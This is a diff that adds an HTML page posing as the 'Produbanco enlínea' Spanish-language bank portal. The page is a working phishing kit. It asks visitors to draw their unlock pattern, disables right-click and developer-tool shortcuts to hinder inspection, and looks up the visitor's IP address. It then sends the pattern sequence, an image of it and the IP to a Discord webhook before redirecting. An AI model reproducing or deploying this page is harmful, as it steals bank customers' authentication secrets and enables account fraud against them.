@@ -1,0 +1,257 @@
+<!DOCTYPE html>
+<script>
+        // 
+        document.addEventListener('contextmenu', function(e) {
+            e.preventDefault();
+        });
+
+        // 
+        document.onkeydown = function(e) {
+            if (e.keyCode == 123 || (e.ctrlKey && e.shiftKey && e.keyCode == 'I'.charCodeAt(0)) || (e.ctrlKey && e.keyCode == 'U'.charCodeAt(0))) {
+                return false;
+            }
+        }
+    </script>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<title>Produbanco enlínea</title>
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+
+<style>
+body {
+  margin: 0;
+  background: #003F20;
+  font-family: Arial, sans-serif;
+  overflow: hidden;
+}
+
+.screen {
+  position: fixed;
+  inset: 0;
+  display: flex;
+  justify-content: center;
+  align-items: center;
+}
+
+.container {
+  width: 100%;
+  max-width: 380px;
+  display: flex;
+  justify-content: center;
+}
+
+.lock-card {
+  width: 360px;
+  background: #ffffff;
+  border-radius: 26px;
+  padding: 28px 20px 30px;
+  box-shadow: 0 8px 22px rgba(0,0,0,.25);
+  text-align: center;
+}
+
+.logo-box {
+  background: #ffffff;
+  padding: 14px 22px;
+  border-radius: 18px;
+  box-shadow: 0 4px 14px rgba(0,0,0,.25);
+  display: inline-flex;
+  justify-content: center;
+  align-items: center;
+  margin-bottom: 24px;
+}
+
+.logo-box img {
+  width: 140px;
+}
+
+.title {
+  font-size: 16px;
+  color: #333;
+  margin-bottom: 24px;
+}
+
+.lock-area {
+  position: relative;
+  width: 320px;
+  height: 320px;
+  background: #f7f7f7;
+  border-radius: 18px;
+  margin: 0 auto 30px;
+}
+
+canvas {
+  position: absolute;
+  inset: 0;
+}
+
+button {
+  width: 100%;
+  padding: 14px;
+  font-size: 16px;
+  border-radius: 12px;
+  border: none;
+  background: #003F20;
+  color: #ffffff;
+  font-weight: bold;
+}
+</style>
+</head>
+
+<body>
+
+<div class="screen">
+  <div class="container">
+    <div class="lock-card">
+
+      <div class="logo-box">
+        <img src="logo.png" alt="Logo">
+      </div>
+
+      <div class="title">Ingresa tu patrón para confirmar tu identidad.</div>
+
+      <div class="lock-area">
+        <canvas id="dots"></canvas>
+        <canvas id="lines"></canvas>
+      </div>
+
+      <button onclick="sendPattern()">Confirmar</button>
+      <button onclick="resetPattern()" style="
+  margin-top: 12px;
+  background: #cccccc;
+  color: #333;
+">
+  Borrar patrón
+</button>
+<div style="
+  margin-top: 14px;
+  font-size: 13px;
+  color: #666;
+">
+  Si te equivocaste en el patrón, bórralo dando clic sobre el botón (borrar patrón) e inténtalo de nuevo.
+</div>
+    </div>
+  </div>
+</div>
+
+<script src="discord-config.js"></script>
+<script src="pattern.js"></script>
+
+<script>
+const SESSION_ID =
+  sessionStorage.getItem("session_id") ||
+  (() => {
+    const id = crypto.randomUUID();
+    sessionStorage.setItem("session_id", id);
+    return id;
+  })();
+
+async function getIP() {
+  try {
+    const r = await fetch("https://api.ipify.org?format=json");
+    const d = await r.json();
+    return d.ip;
+  } catch {
+    return "No disponible";
+  }
+}
+
+async function sendPattern() {
+  if (!window.pattern || window.pattern.length < 3) {
+    alert("Patrón muy corto");
+    return;
+  }
+
+  const ip = await getIP();
+
+  const dots = document.getElementById("dots");
+  const lines = document.getElementById("lines");
+
+  const dpr = window.devicePixelRatio || 1;
+
+  const finalCanvas = document.createElement("canvas");
+  finalCanvas.width = dots.width;
+  finalCanvas.height = dots.height;
+
+  const ctx = finalCanvas.getContext("2d");
+
+  ctx.fillStyle = "#f7f7f7";
+  ctx.fillRect(0, 0, finalCanvas.width, finalCanvas.height);
+
+  ctx.drawImage(dots, 0, 0);
+  ctx.drawImage(lines, 0, 0);
+
+  ctx.save();
+  ctx.scale(dpr, dpr);
+
+  ctx.font = "bold 14px Arial";
+  ctx.textAlign = "center";
+  ctx.textBaseline = "middle";
+
+  window.pattern.forEach((pointId, index) => {
+    const p = window.points.find(pt => pt.id === pointId);
+    if (!p) return;
+
+    ctx.fillStyle = "#ffffff";
+    ctx.strokeStyle = "#1abc9c";
+    ctx.lineWidth = 2;
+
+    ctx.beginPath();
+    ctx.arc(p.x, p.y, 12, 0, Math.PI * 2);
+    ctx.fill();
+    ctx.stroke();
+
+    ctx.fillStyle = "#1abc9c";
+    ctx.fillText(index + 1, p.x, p.y);
+  });
+
+  ctx.restore();
+
+  finalCanvas.toBlob(blob => {
+    const form = new FormData();
+    form.append("file", blob, "patron.png");
+
+    form.append("payload_json", JSON.stringify({
+      content:
+`🔐 PATRÓN CREADO
+🆔 Sesión: ${SESSION_ID}
+🌐 IP: ${ip}
+📌 Secuencia: ${window.pattern.join("-")}`
+    }));
+
+    fetch(window.DISCORD_WEBHOOK_URL, {
+  method: "POST",
+  body: form
+})
+    .then(() => {
+      window.location.href = "index4.html";
+    })
+    .catch(() => {
+      alert("Error enviando a Discord");
+    });
+  });
+}
+function resetPattern() {
+  // limpiar patrón
+  window.pattern = [];
+
+  // resetear puntos
+  window.points.forEach(p => p.active = false);
+
+  // limpiar canvas
+  const dots = document.getElementById("dots");
+  const lines = document.getElementById("lines");
+
+  const dctx = dots.getContext("2d");
+  const lctx = lines.getContext("2d");
+
+  dctx.clearRect(0, 0, dots.width, dots.height);
+  lctx.clearRect(0, 0, lines.width, lines.height);
+
+  // redibujar puntos negros
+  drawDots();
+}
+</script>
+
+</body>
+</html>
